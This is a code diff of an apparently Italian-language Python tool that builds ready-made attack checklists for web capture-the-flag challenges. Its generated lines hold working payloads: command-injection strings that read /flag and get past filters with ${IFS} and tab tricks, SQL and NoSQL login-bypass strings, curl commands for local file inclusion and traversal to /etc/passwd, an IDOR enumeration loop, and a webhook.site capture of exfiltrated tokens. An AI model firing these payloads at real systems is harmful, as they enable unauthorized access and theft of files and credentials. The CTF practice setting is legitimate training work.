@@ -3339,17 +3339,24 @@ def _client_crypto_section():
     cand = [s for s in _harvest_secrets() if not s.startswith("U2FsdGVkX1")][:4]
     pph = cand[0] if cand else "<passphrase-dal-sorgente>"
     b = blob or "<blob-base64-U2FsdGVkX1...-dal-sorgente>"
-    rows = ["    # La flag si calcola NEL BROWSER: non c'e' endpoint server da colpire. Passi:",
-            f"    # reperti dal sorgente -> passphrase: {' '.join(cand) or '(cercala nel JS)'}",
-            "    # 1) decifra IN LOCALE (solo openssl, nessuna IA):",
-            f"    echo '{b}' | base64 -d | openssl enc -aes-256-cbc -d -md md5 -pass pass:'{pph}'",
-            "    #    (CryptoJS usa KDF MD5; se fallisce prova -aes-128-cbc o le altre passphrase sopra)"]
-    if gate:
-        rows += ["    # 2) se c'e' un check client-side (es. uguaglianza a un valore), la flag compare",
-                 "    #    eseguendo la funzione dalla CONSOLE del browser coi valori decifrati -> alert/DOM"]
-    rows += ["    # 3) se invece il dato viene INVIATO a un URL (callback/redirect/fetch), cattura con WEBHOOK:",
-             "    #    crea un endpoint usa-e-getta (es. https://webhook.site), copia l'URL,",
-             "    #    mettilo dove il codice aspetta il callback, poi leggi la richiesta in arrivo (token/flag)."]
+    gv = f"'{gate.group(1)}'" if gate else "il valore atteso dal check (nel JS dopo ===)"
+    rows = [
+        "    # La flag si calcola NEL BROWSER (niente endpoint server). Fai i passi in ordine:",
+        f"    # passphrase trovata nel sorgente: {' '.join(cand) or '(cercala nel JS)'}",
+        "    #",
+        "    # [1] DECIFRA il valore (di solito una PASSWORD) in locale, solo openssl:",
+        f"    echo '{b}' | base64 -d | openssl enc -aes-256-cbc -d -md md5 -pass pass:'{pph}'",
+        "    #     (se fallisce: prova -aes-128-cbc, o le altre passphrase elencate sopra)",
+        "    #",
+        "    # [2] APRI la pagina nel browser e compila il form di login:",
+        f"    #       campo controllato dal check = {gv}",
+        "    #       password/campo-segreto      = l'OUTPUT del comando [1]",
+        "    #     poi premi Login -> parte il ramo corretto e la flag compare (alert o nella pagina).",
+        "    #     se non la vedi: apri la Console (F12) PRIMA del login e guarda li' (alert/console.log).",
+        "    #",
+        "    # [3] SOLO se il dato viene INVIATO a un URL (callback/redirect/fetch): usa un WEBHOOK",
+        "    #     (es. https://webhook.site) come URL di callback e leggi li' il token/flag in arrivo.",
+    ]
     return ("classe CRYPTO CLIENT-SIDE rilevata (flag nel browser) -> scaletta:", rows)
 
 
@@ -3384,33 +3391,49 @@ def _precooked(start, inv, pages):
         exec_like = rce or bool(_CMDI_FIELD.search(fld))
         sql_like = sqll or haspw
         if exec_like:
-            sects.append((f"campo '{fld}' sembra ESEGUIRE comandi (command injection):", [
-                c(f"'{fld}=;cat /flag* 2>/dev/null;/getflag;/readflag'") + "   # file + eseguibili",
-                c(rf"$'{fld}=cat\t/flag*'") + "            # TAB al posto dello spazio (se blocca gli spazi)",
-                c(f"'{fld}=cat${{IFS}}/flag*'") + "       # ${IFS} al posto dello spazio",
-                c(rf"""$'{fld}=cat\t/fl\'a\'g.txt'""") + "   # apici: se blocca la parola 'flag'",
-                "    # se l'output e' TRONCATO, leggilo a finestre e ricomponi (N = lunghezza osservata):",
+            sects.append((f"campo '{fld}' ESEGUE comandi (command injection) -> leggi la flag:", [
+                f"    # il campo '{fld}' finisce in una shell. Prova in ordine; fermati quando esce flag{{...}}.",
+                "    # [1] diretto: leggi i file flag + gli eseguibili tipici",
+                c(f"'{fld}=;cat /flag* 2>/dev/null;/getflag;/readflag'"),
+                "    # [2] se risponde 'niente spazi': stesso comando con TAB al posto dello spazio",
+                c(rf"$'{fld}=cat\t/flag*'"),
+                "    # [3] se blocca ancora: ${IFS} al posto dello spazio",
+                c(f"'{fld}=cat${{IFS}}/flag*'"),
+                "    # [4] se blocca la parola 'flag': spezzala con apici",
+                c(rf"""$'{fld}=cat\t/fl\'a\'g.txt'"""),
+                "    # [5] se vedi solo pochi caratteri (output TRONCATO): leggi a finestre e ricomponi",
+                "    #     N = quanti caratteri vedi per risposta (di solito 10):",
                 f"    N=10; for i in $(seq 0 12); do curl -s '{act}' --data-urlencode "
                 f"$'{fld}=cut\\t-c'$((i*N+1))-$((i*N+N))$'\\t/flag.txt'{rest}; echo; done",
             ]))
         if sql_like:
-            rows = [c(f"\"{fld}=admin'-- -\"") + "            # bypass login",
+            rows = ["    # il login si aggira con una SQL injection nel campo:",
+                    "    # [1] commenta il resto della query ed entra come admin",
+                    c(f"\"{fld}=admin'-- -\""),
+                    "    # [2] oppure condizione sempre vera",
                     c(f"\"{fld}=' OR '1'='1' -- -\"")]
             if haspw:
-                rows.append(c(f"'{fld}[$ne]='") + "               # NoSQL $ne (se e' Mongo/JSON)")
-            sects.append((f"campo '{fld}' -> SQL injection:", rows))
+                rows += ["    # [3] se e' Mongo/JSON (NoSQL): operatore $ne (diverso da nulla)",
+                         c(f"'{fld}[$ne]='")]
+            rows.append("    # successo = entri nell'area riservata / compare flag{...}.")
+            sects.append((f"campo '{fld}' -> SQL injection (bypass login):", rows))
         if not exec_like and not sql_like:
-            sects.append((f"campo '{fld}' -> le due classi piu' comuni:", [
-                c(f"\"{fld}=admin'-- -\"") + "            # SQLi login bypass",
-                c(f"'{fld}=;cat /flag*;/getflag'") + "    # command injection",
+            sects.append((f"campo '{fld}' -> prova le due classi piu' comuni:", [
+                "    # [1] SQL injection (bypass login):",
+                c(f"\"{fld}=admin'-- -\""),
+                "    # [2] command injection (esecuzione comandi):",
+                c(f"'{fld}=;cat /flag*;/getflag'"),
             ]))
 
     for k in sorted({k for _, k in inv["params"]}):
-        sects.append((f"parametro ?{k}= -> file inclusion / path traversal:", [
-            f"    curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php' | base64 -d"
-            "   # sorgente server-side",
-            f"    curl -s --path-as-is '{base}?{k}=../../../../etc/passwd'                           # traversal",
-            f"    curl -s '{base}?{k}=../../../../flag.txt' ; curl -s '{base}?{k}=/flag'             # flag",
+        sects.append((f"parametro ?{k}= -> leggi file dal server (LFI / path traversal):", [
+            f"    # il parametro ?{k}= include un file: leggilo per avere sorgente/flag.",
+            "    # [1] sorgente server-side di una pagina (poi decodifica il base64):",
+            f"    curl -s '{base}?{k}=php://filter/convert.base64-encode/resource=index.php' | base64 -d",
+            "    # [2] file di sistema (conferma che l'inclusione funziona):",
+            f"    curl -s --path-as-is '{base}?{k}=../../../../etc/passwd'",
+            "    # [3] la flag (prova i path piu' comuni):",
+            f"    curl -s '{base}?{k}=../../../../flag.txt' ; curl -s '{base}?{k}=/flag'",
         ]))
 
     for p in (pages or []):                              # endpoint id-based REALE -> IDOR
@@ -3419,7 +3442,8 @@ def _precooked(start, inv, pages):
                     if urllib.parse.urlsplit(urllib.parse.urljoin(p["url"], m)).netloc == sp.netloc
                     and re.search(r'/\d+(?:$|[?/])', urllib.parse.urljoin(p["url"], m))), None)
         if hit:
-            sects.append((f"endpoint id-based reale {hit}<id> -> IDOR:", [
+            sects.append((f"endpoint con id {hit}<numero> -> IDOR (dati di altri utenti):", [
+                "    # cambia l'id e cerca la flag nei record altrui:",
                 f"    for i in $(seq 0 50); do curl -s '{hit}'$i; done | grep -aoE 'flag\\{{[^}}]*\\}}'"]))
             break
     return sects
